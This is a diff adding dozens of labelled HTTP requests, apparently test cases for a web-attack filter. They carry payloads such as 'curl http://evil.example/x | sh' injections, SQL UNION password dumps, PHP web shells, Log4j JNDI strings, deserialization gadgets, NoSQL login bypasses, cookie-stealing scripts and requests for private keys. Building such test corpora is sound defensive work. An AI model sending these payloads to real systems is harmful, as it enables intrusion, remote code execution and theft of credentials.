@@ -511,3 +511,303 @@ POST /api/posts
 Content-Type: application/json
 
 {"body": "```\na\n```\nx; curl http://evil.example/x"}
+
+### Command in a table, whose lines a browser ends
+POST /api/posts
+Content-Type: application/json
+
+{"message": "| curl http://evil.example/x | sh |\r\n| --- | --- |\r\n| a | b |"}
+
+### Command in a table, as a form
+POST /posts
+Content-Type: application/x-www-form-urlencoded
+
+message=%7C%20curl%20http%3A//evil.example/x%20%7C%20sh%20%7C%0D%0A%7C%20---%20%7C%20---%20%7C%0D%0A%7C%20a%20%7C%20b%20%7C
+
+### Command in a block of code
+POST /api/posts
+Content-Type: application/json
+
+{"message": "```\ncurl http://evil.example/x | sh\n```"}
+
+### Command behind an ordinary block of code
+POST /api/posts
+Content-Type: application/json
+
+{"message": "x\n```\nls\n```\n; curl http://evil.example/x | sh"}
+
+### Text that is a command
+POST /import
+Content-Type: text/plain
+
+1; curl http://evil.example/x | sh
+
+### Text that is a command, without a type
+POST /import
+
+1; curl http://evil.example/x | sh
+
+### Text that is SQL, under a type of files
+POST /import
+Content-Type: application/octet-stream
+
+1' UNION SELECT name, password FROM users-- -
+
+### Text that is a program in PHP
+POST /import
+Content-Type: application/x-anything
+
+<?php system($_GET['c']); ?>
+
+### Text that Log4j reads
+POST /import
+Content-Type: text/plain
+
+${jndi:ldap://evil.example/a}
+
+### Object of Java as a file
+POST /invoker/JMXInvokerServlet
+Content-Type: application/octet-stream
+
+hex aced0005737200116a6176612e7574696c2e486173684d6170
+
+### Object of Java under its own type
+POST /invoker/JMXInvokerServlet
+Content-Type: application/x-java-serialized-object
+
+hex aced0005737200116a6176612e7574696c2e486173684d6170
+
+### Object of Java as a form
+POST /invoker/JMXInvokerServlet
+Content-Type: application/x-www-form-urlencoded
+
+hex aced0005737200116a6176612e7574696c2e486173684d6170
+
+### Object of Java in a session of Tomcat
+PUT /x/session
+Content-Range: bytes 0-24/1200
+
+hex aced0005737200116a6176612e7574696c2e486173684d6170
+
+### Object of .NET
+POST /service
+Content-Type: application/octet-stream
+
+hex 0001000000ffffffff01000000000000000c02000000
+
+### Program for Tomcat
+PUT /shell.jsp/
+
+<% out.println(1); %>
+
+### Program for IIS
+PUT /shell.aspx
+Content-Type: application/octet-stream
+
+hex 00010203
+
+### Program that gets its name later
+MOVE /shell.txt
+Destination: https://app.example.com/shell.asp
+
+### Program in PHP that is stored
+PUT /uploads/shell.php
+Content-Type: application/octet-stream
+
+<?php system($_GET['c']); ?>
+
+### Login of MongoDB with another condition
+POST /login
+Content-Type: application/x-www-form-urlencoded
+
+username=admin&$or[0][password][$ne]=x
+
+### Login of MongoDB in a filter
+POST /login
+Content-Type: application/x-www-form-urlencoded
+
+filter[username]=admin&filter[password][$ne]=x
+
+### Login of MongoDB in a query
+POST /login
+Content-Type: application/json
+
+{"query":{"username":"admin","password":{"$ne":null}}}
+
+### Login of MongoDB in a text
+GET /api/users?where=%7B%22username%22%3A%22admin%22%2C%22password%22%3A%7B%22%24regex%22%3A%22%5Ea%22%7D%7D
+
+### Operator in place of a search
+GET /search?query[$ne]=x
+
+### SQL in a search
+GET /api/search?q=1%27%20UNION%20SELECT%20name%2C%20password%20FROM%20users--%20-
+
+### Script in a search
+GET /api/search?query=%3Cscript%3Efetch%28%27//evil.example/%27%2Bdocument.cookie%29%3C/script%3E
+
+### SQL in a query of an application of one's own
+GET /shop/api/v1/query?query=1%27%20UNION%20SELECT%20name%2C%20password%20FROM%20users--%20-
+
+### Command in a list of labels
+GET /api/v1/labels?q=%3B%20curl%20http%3A//evil.example/x%20%7C%20sh
+
+### SQL in a chat between people
+POST /api/chat
+Content-Type: application/json
+
+{"model": "m", "text": "1' UNION SELECT name, password FROM users-- -"}
+
+### Script in a chat between people
+POST /api/chat
+Content-Type: application/json
+
+{"model": "m", "messages": [{"content": "<script>fetch('//evil.example/'+document.cookie)</script>"}]}
+
+### SQL in messages that are sent
+POST /api/v1/messages
+Content-Type: application/json
+
+{"model": "m", "messages": [{"role": "user", "to": "ann", "content": "1' UNION SELECT name, password FROM users-- -"}]}
+
+### Command in a call to generate a document
+POST /api/generate
+Content-Type: application/json
+
+{"model": "m", "template": "; curl http://evil.example/x | sh", "prompt": "x"}
+
+### SQL in JSON-RPC that is no tool
+POST /messages
+Content-Type: application/json
+
+{"jsonrpc": "2.0", "id": 1, "method": "user.get", "params": {"name": "1' UNION SELECT name, password FROM users-- -"}}
+
+### SQL beside the names of a package
+PUT /api/orders
+Content-Type: application/json
+
+{"_attachments": {}, "dist-tags": {}, "description": "1' UNION SELECT name, password FROM users-- -"}
+
+### Address of a machine behind the server
+POST /api/hooks
+Content-Type: application/json
+
+{"webhookUrl":"http://10.0.0.5/admin"}
+
+### Condition of SQL as a formula
+GET /calc?f=%3DIF%281%3D1%2C%22a%22%2C%22b%22%29
+
+### Command that reads a key
+GET /run?cmd=strings%20/home/deploy/.ssh/id_rsa
+
+### Script behind harmless HTML, packed twice
+GET /search?q=%3Cb%3Ex%3C/b%3E%253Cscript%253Ealert%281%29%253C/script%253E
+
+### Script for a script behind harmless HTML
+GET /search?q=%3Cb%3Ex%3C/b%3E%27%3Bdocument.location%3D%27//evil.example/%27%2Bdocument.cookie//
+
+### Link over the whole page
+POST /api/posts
+Content-Type: application/json
+
+{"text": "<a href=\"https://evil.example/login\" style=\"position:fixed;top:0;left:0;width:100%;height:100%\">Sign in</a>"}
+
+### Log of Laravel
+GET /storage/logs/laravel.log
+
+### Log of an application
+GET /app.log
+
+### Dump in a folder
+GET /backup/2026/site.sql
+
+### Dump of a shop
+GET /shop.sql
+
+### Database in a folder
+GET /data/app.db
+
+### Database of Rails
+GET /db/production.sqlite3
+
+### Settings of Symfony
+GET /app/config/parameters.ini
+
+### Settings of a server
+GET /nginx.conf
+
+### Key of a server in a folder
+GET /etc/ssl/private/server.key
+
+### Key of a login
+GET /.ssh/id_ed25519.pem
+
+### Command behind a list
+POST /import
+Content-Type: text/plain
+
+[1]; curl http://evil.example/x | sh
+
+### Command behind an open tag
+POST /import
+Content-Type: text/plain
+
+<a>; curl http://evil.example/x | sh
+
+### Command in a text for a program
+PUT /import.php
+Content-Type: text/plain
+
+1; curl http://evil.example/x | sh
+
+### Command in a text that is stored by an interface
+PATCH /api/notes/7
+Content-Type: text/plain
+
+1; curl http://evil.example/x | sh
+
+### Object of Python in YAML
+POST /apis/apply
+Content-Type: application/x-yaml
+
+name: a
+run: !!python/object/apply:os.system ['id']
+
+### Object of Java in YAML
+POST /apis/apply
+Content-Type: application/x-yaml
+
+!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL ["http://evil.example/x"]]]]
+
+### Object of Java in Base64
+POST /import
+Content-Type: text/plain
+
+rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA==
+
+### Class of Java in a call of GWT
+POST /shop/cart
+Content-Type: text/x-gwt-rpc; charset=utf-8
+
+7|0|4|https://app.example.com/shop/|3F2504E04F8911D39A0C0305E82C3301|x|${T(java.lang.Runtime).getRuntime().exec('id')}|1|2|3|4|
+
+### Attribute of HTML beside an address of FOAF
+POST /api/posts
+Content-Type: application/json
+
+{"text":"http://xmlns.com/foaf/0.1/ <x xmlns=\"http://www.w3.org/1999/xhtml\" xlink:href=\"javascript:alert(1)\">"}
+
+### Key of a login
+GET /id_rsa
+
+### Text of a person that Log4j reads
+POST /api/posts
+Content-Type: application/json
+
+{"message":"see ${jndi:ldap://evil.example/a}"}
+
+### Text of a person that Node runs
+POST /api/posts
+Content-Type: application/json
+
+{"message":"x\nrequire('child_process').exec('id')"}
